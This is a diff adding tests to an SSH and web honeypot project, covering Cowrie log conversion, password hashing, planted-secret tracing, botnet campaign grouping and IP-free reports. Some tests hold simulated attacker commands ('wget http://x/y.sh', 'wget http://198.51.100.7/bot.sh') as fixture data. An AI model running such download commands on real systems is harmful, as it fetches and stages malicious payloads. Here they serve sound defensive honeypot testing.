@@ -291,3 +291,117 @@ def test_stats_ignore_prelaunch_and_local(env):
     assert build_stats.build(args, cfg)["totals"]["requests"] == 1
     args.launch_at = "2999-01-01T00:00:00Z"
     assert build_stats.build(args, cfg)["totals"]["requests"] == 0
+
+
+# ---------------------------------------------------------------- SSH honeypot
+def _cowrie(eventid, **kw):
+    return {"eventid": eventid, "src_ip": "203.0.113.50", "session": "abc123", **kw}
+
+
+def test_ssh_plugin_never_keeps_rare_passwords_in_plain_text():
+    from honeytrail.cowrie_output import convert
+    from honeytrail.eventlog import pw_key
+    key = pw_key("test-secret")
+    rare = convert(_cowrie("cowrie.login.success", username="root", password="Zq9!uniqueRealLooking"), key)
+    common = convert(_cowrie("cowrie.login.failed", username="root", password="123456"), key)
+    assert "Zq9" not in json.dumps(rare) and rare["pw_hmac"] and rare["success"] is True
+    assert common["pw"] == "123456"
+    # Password changes typed into the fake shell are dropped entirely.
+    assert convert(_cowrie("cowrie.command.chpasswd", input="root:NewSecret1"), key) is None
+
+
+def test_ssh_plugin_tags_commands_and_cleans_them():
+    from honeytrail.cowrie_output import convert
+    from honeytrail.eventlog import pw_key
+    ev = convert(_cowrie("cowrie.command.input", input="cd /tmp; wget http://x/y.sh\x1b[2J" + "A" * 2000),
+                 pw_key("k"))
+    assert "T1105" in ev["techniques"] and "\x1b" not in ev["cmd"] and len(ev["cmd"]) < 600
+
+
+def test_ssh_config_keeps_plaintext_logs_off_and_forwarding_off():
+    import configparser
+    c = configparser.ConfigParser(interpolation=None)
+    c.read(os.path.join(ROOT, "deploy", "cowrie", "cowrie.cfg"))
+    assert c.get("output_jsonlog", "enabled") == "false"
+    assert c.get("output_textlog", "enabled") == "false"
+    assert c.get("output_honeytrail", "enabled") == "true"
+    assert c.get("ssh", "forwarding") == "false"
+    assert c.get("honeypot", "hostname") != "svr04", "Cowrie's default hostname is a known giveaway"
+    unit = open(os.path.join(ROOT, "deploy", "systemd", "honeytrail-cowrie.service")).read()
+    assert "StandardOutput=null" in unit, "Cowrie's own console log contains plain-text passwords"
+
+
+def test_ssh_login_with_planted_secret_traces_to_download(env, tmp_path):
+    client, ext, cfg, events = env
+    env_file = client.get("/.env", environ_base={"REMOTE_ADDR": "203.0.113.7"}).data.decode()
+    pw = re.search(r"^DB_PASSWORD=(.+)$", env_file, re.M).group(1)
+    from honeytrail.cowrie_output import convert
+    from honeytrail.eventlog import pw_key
+    ssh_log = tmp_path / "ssh.jsonl"
+    key = pw_key(cfg.secret)
+    with open(ssh_log, "w") as f:
+        for i in range(4):
+            for e in (_cowrie("cowrie.session.connect", protocol="ssh"),
+                      _cowrie("cowrie.command.input", input="wget http://198.51.100.7/bot.sh")):
+                e["src_ip"] = f"198.51.100.{i}"
+                f.write(json.dumps(convert(e, key)) + "\n")
+        f.write(json.dumps(convert(_cowrie("cowrie.login.success", username="root", password=pw), key)) + "\n")
+    from stats import build_stats
+    args = type("A", (), {"events": [cfg.event_log, str(ssh_log)], "state": cfg.state_db, "mail_dir": None,
+                          "geoip_city": None, "geoip_asn": None, "launch_at": None})
+    stats = build_stats.build(args, cfg)
+    hit = [r for r in stats["trackers"]["recent"] if r["tracker"] == "planted_secret_reused_ssh"]
+    assert hit and hit[0]["confidence"] == "high" and hit[0]["issued_path"] == "/.env"
+    assert stats["ssh"]["connections"] == 4 and stats["ssh"]["login_attempts"] == 1
+    text = json.dumps(stats)
+    assert pw not in text and "198.51.100." not in text
+    assert stats["ssh"]["top_commands"][0]["label"] == "wget hxxp://198[.]51[.]100[.]7/bot.sh"
+
+
+# ---------------------------------------------------------------- campaigns, reputation, weekly report
+def test_campaigns_group_ips_running_the_same_script(env, monkeypatch):
+    client, ext, cfg, events = env
+    for i in range(4):  # one "botnet": same paths in the same order, from 4 IPs
+        for p in ("/wp-login.php", "/.env", "/wp-config.php.bak"):
+            client.get(p, environ_base={"REMOTE_ADDR": f"198.51.100.{i}"})
+    client.get("/readme.html", environ_base={"REMOTE_ADDR": "203.0.113.77"})
+    from stats import build_stats
+    monkeypatch.delenv("HT_ABUSEIPDB_KEY", raising=False)
+    args = type("A", (), {"events": [cfg.event_log], "state": cfg.state_db, "mail_dir": None, "geoip_city": None,
+                          "geoip_asn": None, "launch_at": None})
+    stats = build_stats.build(args, cfg)
+    camp = stats["campaigns"]
+    assert len(camp) == 1 and camp[0]["ips"] == 4 and camp[0]["label"].startswith("/wp-login.php → /.env")
+    assert "198.51.100" not in json.dumps(stats)
+
+
+def test_reputation_lookups_are_capped_cached_and_aggregated(tmp_path):
+    from stats.reputation import Reputation, summarize
+    calls = []
+
+    def fake(ip):
+        calls.append(ip)
+        return {"abuseConfidenceScore": 100 if ip.endswith(".1") else 0, "totalReports": 5 if ip.endswith(".1") else 0,
+                "usageType": "Data Center/Web Hosting/Transit", "isTor": False, "ipAddress": ip, "domain": "x"}
+    rep = Reputation(str(tmp_path / "r.sqlite3"), "k", max_new_per_run=2, fetch=fake)
+    ips = ["192.0.2.1", "192.0.2.2", "192.0.2.3"]
+    assert len(rep.lookup_many(ips)) == 2 and len(calls) == 2, "capped per run"
+    known = rep.lookup_many(ips)
+    assert len(known) == 3 and len(calls) == 3, "cached ones are not fetched again"
+    s = summarize(known)
+    assert s["checked"] == 3 and s["pct_already_reported"] == 33.3
+    assert "192.0.2" not in json.dumps(s) and "domain" not in json.dumps(known)
+
+
+def test_weekly_report_has_no_ips():
+    from stats.weekly_report import build_report
+    demo = json.load(open(os.path.join(ROOT, "dashboard", "demo-stats.json")))
+    body = build_report(demo)
+    assert "Honeytrail weekly report" in body and "SSH:" in body
+    assert not re.search(r"\b\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}\b", body)
+
+
+def test_sigma_rules_parse():
+    sigma = pytest.importorskip("sigma.collection")
+    rules = sigma.SigmaCollection.load_ruleset([os.path.join(ROOT, "detections", "sigma")]).rules
+    assert len(rules) >= 6 and not any(r.errors for r in rules)
